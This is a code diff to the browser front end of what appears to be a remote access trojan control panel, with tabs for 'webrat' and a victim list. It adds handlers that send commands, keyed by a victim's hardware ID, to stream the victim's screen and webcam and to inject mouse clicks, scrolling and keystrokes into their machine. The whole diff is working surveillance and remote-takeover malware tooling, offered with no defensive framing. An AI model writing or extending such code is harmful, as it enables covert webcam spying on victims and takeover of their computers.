@@ -81,6 +81,7 @@
     if (procsTimer) { clearInterval(procsTimer); procsTimer = null; }
     stopFpsCounter();
     sendWS({ type: 'unwatch' });
+    if (currentClientHwid) sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all' });
     activeStream = null;
     if (tab === 'webrat') renderWebRatPage();
     else if (tab === 'userlist') { renderUserList(); startVictimsPoll(); }
@@ -155,6 +156,9 @@
   }
 
   function backToMain() {
+    if (currentClientHwid) {
+      sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all' });
+    }
     sendWS({ type: 'unwatch' });
     currentClientHwid = null; activeStream = null;
     stopFpsCounter();
@@ -168,7 +172,9 @@
     if (procsTimer) { clearInterval(procsTimer); procsTimer = null; }
     activeStream = null;
     stopFpsCounter();
-    sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all' });
+    if (currentClientHwid) {
+      sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all' });
+    }
 
     if (action === 'remote') {
       const monitors = currentDevices.monitors || [];
@@ -192,23 +198,55 @@
         </div>`;
       const toggle = document.getElementById('remoteToggle');
       const select = document.getElementById('monitorSelect');
+      const img = document.getElementById('remoteImg');
       toggle.checked = false;
       toggle.addEventListener('change', () => {
         const empty = document.getElementById('remoteEmpty');
-        const img = document.getElementById('remoteImg');
         if (toggle.checked) {
           activeStream = 'remote';
           empty.style.display = 'none'; img.style.display = 'block';
+          img.src = '';
           sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'remote', device: select.value }) });
           startFpsCounter();
         } else {
           activeStream = null;
           empty.style.display = 'block'; img.style.display = 'none';
+          img.src = '';
           sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'remote' });
           stopFpsCounter();
           const el = document.getElementById('fpsLabel'); if (el) el.textContent = '0 fps';
         }
       });
+      img.addEventListener('click', (e) => {
+        const rect = img.getBoundingClientRect();
+        const x = Math.round((e.clientX - rect.left) * img.naturalWidth / rect.width);
+        const y = Math.round((e.clientY - rect.top) * img.naturalHeight / rect.height);
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'click', x, y, button: 'left' }) });
+      });
+      img.addEventListener('dblclick', (e) => {
+        const rect = img.getBoundingClientRect();
+        const x = Math.round((e.clientX - rect.left) * img.naturalWidth / rect.width);
+        const y = Math.round((e.clientY - rect.top) * img.naturalHeight / rect.height);
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'dblclick', x, y, button: 'left' }) });
+      });
+      img.addEventListener('contextmenu', (e) => {
+        e.preventDefault();
+        const rect = img.getBoundingClientRect();
+        const x = Math.round((e.clientX - rect.left) * img.naturalWidth / rect.width);
+        const y = Math.round((e.clientY - rect.top) * img.naturalHeight / rect.height);
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'click', x, y, button: 'right' }) });
+      });
+      img.addEventListener('wheel', (e) => {
+        e.preventDefault();
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'wheel', delta: e.deltaY > 0 ? -1 : 1 }) });
+      }, { passive: false });
+
+      document.addEventListener('keydown', keyHandler);
+      function keyHandler(e) {
+        if (currentTab !== 'userlist' || activeStream !== 'remote') return;
+        if (e.repeat) return;
+        sendWS({ type: 'command', id: 'key-' + Date.now(), hwid: currentClientHwid, cmd: 'keyboard', payload: JSON.stringify({ type: 'key', code: e.keyCode, down: true }) });
+      }
     } else if (action === 'webcam') {
       const cams = currentDevices.cameras || [];
       const opts = cams.length
@@ -231,17 +269,20 @@
         </div>`;
       const toggle = document.getElementById('webcamToggle');
       const select = document.getElementById('cameraSelect');
+      const img = document.getElementById('webcamImg');
+      toggle.checked = false;
       toggle.addEventListener('change', () => {
         const empty = document.getElementById('webcamEmpty');
-        const img = document.getElementById('webcamImg');
         if (toggle.checked) {
           activeStream = 'webcam';
           empty.style.display = 'none'; img.style.display = 'block';
+          img.src = '';
           sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'webcam', device: select.value }) });
           startFpsCounter();
         } else {
           activeStream = null;
           empty.style.display = 'block'; img.style.display = 'none';
+          img.src = '';
           sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'webcam' });
           stopFpsCounter();
           const el = document.getElementById('fpsLabel'); if (el) el.textContent = '0 fps';
